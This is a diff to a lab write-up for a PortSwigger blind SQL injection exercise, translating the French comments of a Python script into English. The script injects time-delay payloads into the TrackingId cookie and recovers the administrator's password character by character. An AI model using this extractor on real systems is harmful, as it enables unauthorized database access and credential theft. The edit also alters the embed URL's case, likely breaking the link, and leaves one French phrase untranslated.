@@ -25,7 +25,7 @@ layout:
 
 ### Blind SQL Injection with Time Delays and Information Retrieval
 
-{% embed url="https://portswigger.net/web-security/sql-injection/blind/lab-time-delays-info-retrieval" %}
+{% embed URL="https://portswigger.net/web-security/SQL-injection/blind/lab-time-delays-info-retrieval" %}
 
 The value of the `TrackingId` cookie is interpolated in a  synchronous  SQL query. A conditional break (`SLEEP` / `pg_sleep`) is triggered when an assertion is true; The information is derived by measuring the response time (i.e. delay if true condition).
 
@@ -105,20 +105,20 @@ This script measures latency and reconstructs character by character. Parameters
 #!/usr/bin/env python3
 """
 Time-based blind SQLi extractor (Postgres / MySQL)
-Usage: configurer TARGET, BASE_TRACKING, SESSION, DBMS, puis lancer.
-Ne lancer QUE en environnement autorisé.
+Usage: configure TARGET, BASE_TRACKING, SESSION, DBMS, then run.
+Run ONLY in an authorized environment.
 """
 
 import requests, time, string, sys, signal
 
 # ------------- CONFIG -------------
 TARGET = "https://EXAMPLE.web-security-academy.net/"
-BASE_TRACKING = "test"            # partie légitime du TrackingId
+BASE_TRACKING = "test"            # legitimate part of the TrackingId
 SESSION_VALUE = "SESSION_VALUE"
 DBMS = "postgres"                 # "postgres" or "mysql"
-SLEEP_SEC = 5                     # delay provoqué côté serveur
-THRESHOLD = SLEEP_SEC - 1.0       # si réponse > threshold => condition vraie
-ALPHABET = string.ascii_lowercase + string.digits  # à adapter
+SLEEP_SEC = 5                     # server-side delay triggered
+THRESHOLD = SLEEP_SEC - 1.0       # if response > threshold => condition is true
+ALPHABET = string.ascii_lowercase + string.digits  # adjust as needed
 MAX_LEN = 30
 TIMEOUT = SLEEP_SEC + 5
 # ------------- /CONFIG -------------
@@ -135,7 +135,7 @@ def build_payload(sgdb, pos, ch):
         cond = f"IF(SUBSTRING((SELECT password FROM users WHERE username='administrator' LIMIT 1),{pos},1)='{ch}', SLEEP({SLEEP_SEC}), 0)"
         payload = f"{BASE_TRACKING}' OR {cond}-- -"
     else:
-        raise ValueError("DBMS non supporté")
+        raise ValueError("Unsupported DBMS")
     return payload
 
 def send_request(payload):
@@ -156,7 +156,7 @@ def extract_password():
             payload = build_payload(DBMS, pos, ch)
             _, dt = send_request(payload)
             if dt is None:
-                print("[!] requête échouée, retryer ou vérifier la connexion")
+                print("[!] request failed, retry or check the connection")
                 sys.exit(1)
             # debug: print(f"pos={pos} try={ch} dt={dt:.2f}s")
             if dt > THRESHOLD:
@@ -165,19 +165,19 @@ def extract_password():
                 found = True
                 break
         if not found:
-            print(f"[-] Aucun caractère trouvé en position {pos} -> fin probable")
+            print(f"[-] No character found at position {pos} -> fin probable")
             break
     return pwd
 
 def sigint_handler(sig, frame):
-    print("\nInterrompu. Sortie.")
+    print("\nInterrupted. Exiting.")
     sys.exit(0)
 
 if __name__ == "__main__":
     signal.signal(signal.SIGINT, sigint_handler)
-    print("[*] Début extraction (time-based)")
+    print("[*] Starting extraction (time-based)")
     recovered = extract_password()
-    print(f"\n[=] Mot de passe récupéré (partiel/estimé): {recovered}\n")
+    print(f"\n[=] Recovered password (partial/estimated): {recovered}\n")
 ```
 
 * For **Postgres**, `DBMS="postgres"`.
